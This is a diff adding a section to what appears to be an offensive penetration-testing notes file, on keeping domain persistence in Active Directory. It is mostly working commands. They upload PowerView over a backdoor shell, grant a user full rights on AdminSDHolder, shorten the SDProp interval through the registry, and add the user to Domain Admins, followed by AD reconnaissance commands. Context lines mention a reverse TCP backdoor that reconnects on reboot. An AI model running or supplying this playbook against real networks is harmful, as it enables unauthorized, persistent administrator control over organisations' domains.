@@ -373,3 +373,45 @@ upload /home/attacker/payload.exe
 
 # Switch to Windows 11 and reboot. This backdoor will be reconnected every time when Windows 11 was rebooted.
 ```
+
+## Maintain Domain Persistence by Exploiting Active Directory Objects
+
+```bash
+# Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "Exploit.exe".
+
+# Add a standard user to the AdminSDHolder directory and from there to the Domain Admins group, to maintain persistence in the domain
+
+upload -r /home/attacker/PowerTools-master C:\\Users\\Administrator\\Downloads
+shell
+cd C:\Windows\System32
+powershell
+cd C:\Users\Administrator\Downloads\PowerView
+Import-Module ./powerview.psm1
+
+Add-ObjectAcl -TargetADSprefix 'CN=AdminSDHolder,CN=System' -PrincipalSamAccountName Martin -Verbose -Rights All
+
+# Check "ActiveDirectoryRights: GenericAll"
+Get-ObjectAcl -SamAccountName "Martin" -ResolveGUIDs
+
+# Reduce the time interval of SDProp to 3 minutes
+REG ADD HKLM\SYSTEM\CurrentControlSet\Services\NTDS\Parameters /V AdminSDProtectFrequency /T REG_DWORD /F /D 300
+
+# Add Martin to Domain Admins group
+net group "Domain Admins" Martin /add /domain
+
+# Other PowerView commands
+Get-ADDomain
+Get-NetDomain
+Get-DomainPolicy
+Get-NetDomainController
+Get-NetUser
+Get-NetComputer
+Get-NetGroup
+Invoke-ShareFinder -Verbose
+Get-NetForest
+Get-NetGPO
+Get-NetGPO | select displayname
+
+# Users with modification rights for a group
+Get-NetGPO | %{Get-ObjectAcl -ResolveGUIDs -Name $_.Name}
+```
